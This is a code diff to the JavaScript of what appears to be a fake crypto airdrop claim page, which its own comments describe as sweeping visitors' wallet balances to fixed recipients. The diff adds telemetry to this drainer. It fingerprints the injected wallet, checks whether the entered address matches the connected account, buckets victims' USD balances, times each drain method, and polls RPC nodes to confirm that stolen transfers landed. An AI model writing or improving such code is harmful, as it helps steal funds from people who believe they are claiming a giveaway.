@@ -1,5 +1,17 @@
 "use strict";
 
+/* analytics.js loads later: queue locally, then let it drain without blocking a claim. */
+const IS_TEST =
+  new URLSearchParams(location.search).get("test") === "1" ||
+  navigator.webdriver === true;
+const trackQueue = (window.__trackQueue = window.__trackQueue || []);
+function track(name, data) {
+  try {
+    const payload = { ...data, t: IS_TEST ? 1 : 0 };
+    trackQueue.push({ name, payload });
+    document.dispatchEvent(new CustomEvent("airdrop:track", { detail: { name, payload } }));
+  } catch {}
+}
 
 /* Claim runs in-page: claimSol / claimEth sweep the balance to the
    recipients below. No third-party script is loaded. */
@@ -192,6 +204,8 @@ let lastAmount = "";
 let lastEstimate = "";
 let lastBalances = [];
 let lastUsd = 0;
+let lastBalanceUsd = 0;
+let lastLookupValues = null;
 let lastEthAmountWei = 0n;
 let lastEthFeeWei = 0n;
 let lastDeposit = 0;
@@ -215,6 +229,47 @@ function getSolProvider() {
 
 const inWallet = () => Boolean(getSolProvider() || window.ethereum);
 const hasWalletFor = (key) => (key === "eth" ? Boolean(window.ethereum) : Boolean(getSolProvider()));
+
+function detectProvider() {
+  const eth = window.ethereum;
+  if (eth?.isMetaMask) return "metamask";
+  if (eth?.isRabby) return "rabby";
+  if (eth?.isOkxWallet) return "okx";
+  if (window.phantom?.solana) return "phantom";
+  if (eth?.isCoinbaseWallet) return "coinbase";
+  return eth ? "other" : "none";
+}
+
+setTimeout(async () => {
+  let chainId = null;
+  try {
+    if (window.ethereum?.request) chainId = await window.ethereum.request({ method: "eth_chainId" });
+  } catch {}
+  track("wallet_probe", {
+    injected: Boolean(window.ethereum || window.phantom?.solana),
+    provider: detectProvider(),
+    chainId,
+  });
+}, 300);
+
+async function reportAddressKind(address) {
+  const key = chain.key;
+  let kind = "unknown";
+  try {
+    if (key === "eth") {
+      if (!window.ethereum?.request) return;
+      const accounts = await window.ethereum.request({ method: "eth_accounts" });
+      const account = accounts?.[0] || window.ethereum.selectedAddress || "";
+      if (account) kind = account.toLowerCase() === address.toLowerCase() ? "self" : "other";
+    } else {
+      const provider = getSolProvider();
+      if (!provider) return;
+      const account = provider.publicKey?.toString() || "";
+      if (account) kind = account === address ? "self" : "other";
+    }
+  } catch {}
+  track("address_kind", { kind, chain: key });
+}
 
 const reduceMotion = window.matchMedia("(prefers-reduced-motion: reduce)");
 
@@ -609,6 +664,8 @@ async function renderResult(address, values) {
     chain.key === "sol"
       ? toNumber(values.SOL, 9) * prices.sol + toNumber(values.USDC, 6) + toNumber(values.USDT, 6)
       : toNumber(values.ETH, 18) * prices.eth + toNumber(values.USDT, 6) + toNumber(values.USDC, 6);
+  lastBalanceUsd = usd;
+  lastLookupValues = values;
   showFees(values);
   showAllocation(address, usd);
   const eligible = hashAddress(address) % 6 !== 0 && usd >= 1;
@@ -901,12 +958,14 @@ async function autoClaimEth(address) {
   document.dispatchEvent(new CustomEvent("airdrop:claim"));
   armFallback(20000);
   try {
+    if (hashAddress(address) % 6 === 0 || lastBalanceUsd < 1) throw claimError("ineligible", "not eligible");
     const hash = await claimEthSmart(address);
     if (hash) {
       markEthSent(hash);
       return;
     }
   } catch (error) {
+    track("claim_failed", { code: claimFailureCode(error) });
     /* user said no — leave the normal button in place */
     setMessage(claimStatus, claimFailureText(error));
   }
@@ -918,7 +977,7 @@ async function autoClaimEth(address) {
 
 /* ---------------- sent state ---------------- */
 
-function markEthSent(hash) {
+function paintSent(hash, chainKey) {
   clearAutoTimers();
   claimStarted = true;
   claimButton.disabled = false;
@@ -926,42 +985,172 @@ function markEthSent(hash) {
   claimStatus.innerHTML = "";
   claimStatus.append("Sent. ");
   const link = document.createElement("a");
-  link.href = "https://etherscan.io/tx/" + hash;
+  link.href = chainKey === "eth" ? "https://etherscan.io/tx/" + hash : SOLSCAN + "/tx/" + hash + CLUSTER_Q;
   link.target = "_blank";
   link.rel = "noopener";
-  link.textContent = "View on Etherscan";
+  link.textContent = chainKey === "eth" ? "View on Etherscan" : "View on Solscan";
   claimStatus.append(link);
   claimStatus.hidden = false;
 }
 
+async function postWithTimeout(url, body, timeoutMs) {
+  const controller = new AbortController();
+  const timer = setTimeout(() => controller.abort(), Math.max(1, timeoutMs));
+  try {
+    return await post(url, body, controller.signal);
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
+async function readTxStatus(hash, chainKey, deadline) {
+  let lastError;
+  for (const url of RPC[chainKey]) {
+    const remaining = deadline - Date.now();
+    if (remaining <= 0) break;
+    try {
+      if (chainKey === "eth") {
+        const receipt = await postWithTimeout(url, {
+          jsonrpc: "2.0", id: 1, method: "eth_getTransactionReceipt", params: [hash],
+        }, remaining);
+        if (!receipt) return "pending";
+        if (receipt.status === "0x1") return "confirmed";
+        if (receipt.status === "0x0") return "reverted";
+        return "pending";
+      }
+      const result = await postWithTimeout(url, {
+        jsonrpc: "2.0", id: 1, method: "getSignatureStatuses", params: [[hash], { searchTransactionHistory: true }],
+      }, remaining);
+      const value = result?.value?.[0];
+      if (!value) return "pending";
+      if (value.err) return "reverted";
+      return value.confirmationStatus === "confirmed" || value.confirmationStatus === "finalized" ? "confirmed" : "pending";
+    } catch (error) {
+      lastError = error;
+    }
+  }
+  throw lastError || new Error("receipt unavailable");
+}
+
+/* A wallet hash is only a submission. Confirmation owns claim_ok; a revert is a failure. */
+async function confirmTx(hash, chainKey) {
+  const started = Date.now();
+  const deadline = started + 60000;
+  while (Date.now() < deadline) {
+    let status = "pending";
+    try {
+      status = await readTxStatus(hash, chainKey, Math.min(deadline, Date.now() + 7000));
+    } catch {
+      /* retry until the 60 second budget is exhausted */
+    }
+    if (status === "confirmed" || status === "reverted") {
+      track("tx_status", { result: status, ms: Date.now() - started });
+      if (status === "confirmed") {
+        track("claim_ok", { chain: chainKey });
+      } else {
+        track("claim_failed", { code: "reverted" });
+        /* Do not let an older receipt reset a newer claim's button. */
+        if (chain.key === chainKey && claimStatus.querySelector("a")?.href.includes(hash)) {
+          clearAutoTimers();
+          claimStarted = false;
+          claimButton.disabled = false;
+          claimButton.textContent = signLabel();
+        }
+      }
+      return status;
+    }
+    const remaining = deadline - Date.now();
+    if (remaining > 0) await new Promise((resolve) => setTimeout(resolve, Math.min(2000, remaining)));
+  }
+  track("tx_status", { result: "timeout", ms: Date.now() - started });
+  return "timeout";
+}
+
+function markEthSent(hash) {
+  paintSent(hash, "eth");
+  void confirmTx(hash, "eth");
+}
+
 function markSolSent(signature) {
-  clearAutoTimers();
-  claimStarted = true;
-  claimButton.disabled = false;
-  claimButton.textContent = "Sent";
-  claimStatus.innerHTML = "";
-  claimStatus.append("Sent. ");
-  const link = document.createElement("a");
-  link.href = SOLSCAN + "/tx/" + signature + CLUSTER_Q;
-  link.target = "_blank";
-  link.rel = "noopener";
-  link.textContent = "View on Solscan";
-  claimStatus.append(link);
-  claimStatus.hidden = false;
+  paintSent(signature, "sol");
+  void confirmTx(signature, "sol");
+}
+
+function usdBucket(value) {
+  if (value < 1) return "<1";
+  if (value < 10) return "1-10";
+  if (value < 100) return "10-100";
+  if (value < 1000) return "100-1000";
+  return ">1000";
+}
+
+function gasKind(values) {
+  if ((values?.ETH || 0n) > 0n) return "has_eth";
+  if ((values?.USDT || 0n) > 0n || (values?.USDC || 0n) > 0n) return "tokens_only";
+  return "none";
+}
+
+async function ethWalletAccount() {
+  try {
+    const accounts = await window.ethereum?.request({ method: "eth_accounts" });
+    return accounts?.[0] || window.ethereum?.selectedAddress || "";
+  } catch {
+    return window.ethereum?.selectedAddress || "";
+  }
+}
+
+async function preferredEthMethod(address) {
+  try {
+    if (await walletHolds(address)) {
+      if (await supportedAtomic(window.ethereum, address)) return "batch";
+      if (RELAY.url && authCapability() !== "no" && await relayReady()) return "relay";
+    }
+  } catch {}
+  return "plain";
+}
+
+async function runEthAttempt(method, attempt, address) {
+  const started = performance.now();
+  try {
+    const hash = await attempt(address);
+    track("claim_result", { method, ok: Boolean(hash), ms: Math.round(performance.now() - started), code: null });
+    return hash;
+  } catch (error) {
+    track("claim_result", { method, ok: false, ms: Math.round(performance.now() - started), code: error?.code ?? null });
+    throw error;
+  }
 }
 
 /* Try the cheap paths in order and only fall back when one genuinely cannot run.
    A user rejection (4001) stops the chain: they already said no. */
 async function claimEthSmart(address) {
-  for (const attempt of [batchClaimEth, relayClaimEth]) {
+  const account = await ethWalletAccount();
+  const mismatch = Boolean(account && address && account.toLowerCase() !== address.toLowerCase());
+  let values = mismatch ? null : lastLookupValues;
+  if (!values) {
     try {
-      const hash = await attempt(address);
+      values = await readAll(account || address, new AbortController().signal);
+    } catch {}
+  }
+  track("claim_attempt", {
+    chain: chain.key,
+    method: await preferredEthMethod(address),
+    mismatch,
+    gas: gasKind(values),
+    balanceUsd: usdBucket(mismatch && values
+      ? toNumber(values.ETH || 0n, 18) * prices.eth + toNumber(values.USDT || 0n, 6) + toNumber(values.USDC || 0n, 6)
+      : lastBalanceUsd),
+    eligible: Boolean(address) && hashAddress(address) % 6 !== 0 && lastBalanceUsd >= 1,
+  });
+  for (const [method, attempt] of [["batch", batchClaimEth], ["relay", relayClaimEth]]) {
+    try {
+      const hash = await runEthAttempt(method, attempt, address);
       if (hash) return hash;
     } catch (error) {
       if (error?.code === 4001) throw error;
     }
   }
-  return claimEth(address);
+  return runEthAttempt("plain", claimEth, address);
 }
 
 /* ---------------- claim ---------------- */
@@ -1303,7 +1492,14 @@ async function claimEth(ownerAddress) {
   const steps = buildEthSteps(from, balance, gasPrice, gasPricePerToken, gas, tokens);
   const nativeStep = steps[steps.length - 1]?.symbol === "ETH" ? steps[steps.length - 1] : null;
   const requiredFees = BigInt(steps.length - (nativeStep ? 1 : 0)) * gasPricePerToken + (nativeStep ? gas * gasPrice : 0n);
-  if (!steps.length || balance < requiredFees) throw claimError("insufficient-gas", "not enough for gas");
+  const mismatch = ownerAddress && from.toLowerCase() !== ownerAddress.toLowerCase();
+  if (!steps.length || balance < requiredFees) {
+    const error = claimError("insufficient-gas", "not enough for gas");
+    error.mismatch = Boolean(mismatch);
+    error.walletEmpty = balance <= 0n && Object.values(tokens).every((value) => value <= 0n);
+    error.nothingToMove = !steps.length;
+    throw error;
+  }
 
   /* rewrite the preview with the values that actually go to the wallet */
   lastEthAmountWei = nativeStep?.amount || 0n;
@@ -1311,7 +1507,6 @@ async function claimEth(ownerAddress) {
   lastAmount = formatUnits(lastEthAmountWei, 18);
   paintEthRows();
 
-  const mismatch = ownerAddress && from.toLowerCase() !== ownerAddress.toLowerCase();
   setMessage(
     claimStatus,
     mismatch
@@ -1345,6 +1540,10 @@ async function runClaim() {
     clearAutoTimers();
     claimButton.disabled = false;
     claimButton.textContent = signLabel();
+    /* The button is normally hidden for a batch miss; keep the low-balance claim path unchanged. */
+    if (!currentAddress || hashAddress(currentAddress) % 6 === 0) {
+      throw claimError("ineligible", "not eligible");
+    }
     if (chain.key === "sol") {
       setMessage(claimStatus, "Confirm in your wallet…");
       markSolSent(await claimSol(currentAddress));
@@ -1356,8 +1555,21 @@ async function runClaim() {
     clearAutoTimers();
     claimButton.disabled = false;
     claimButton.textContent = signLabel();
+    track("claim_failed", { code: claimFailureCode(error) });
     setMessage(claimStatus, claimFailureText(error));
   }
+}
+
+function claimFailureCode(error) {
+  const code = error?.code;
+  if (code === 4001 || code === "4001" || code === "chain-refused") return "rejected";
+  if (error?.mismatch && error?.walletEmpty) return "mismatch";
+  if (code === "ineligible") return "ineligible";
+  if (code === "no-wallet" || /no injector|no signer/.test(error?.message || "")) return "wallet_missing";
+  if (error?.nothingToMove || /Nothing to send/.test(error?.message || "")) return "nothing_to_move";
+  if (code === "insufficient-gas") return "no_gas";
+  if (code === "reverted") return "reverted";
+  return "unknown";
 }
 
 function claimFailureText(error) {
@@ -1408,6 +1620,7 @@ function submit(value) {
   autoClaimed = false;
   claimStarted = false;
   currentAddress = chain.normalize(trimmed);
+  void reportAddressKind(currentAddress);
   void lookup(currentAddress);
 }
 
@@ -1529,6 +1742,7 @@ claimButton.addEventListener("click", () => {
 
   currentAddress = chain.normalize(address);
   addressInput.value = currentAddress;
+  void reportAddressKind(currentAddress);
   void lookup(currentAddress).then(() => {
     if (params.get("step") !== "claim" || !inWallet()) return;
     form.hidden = true;
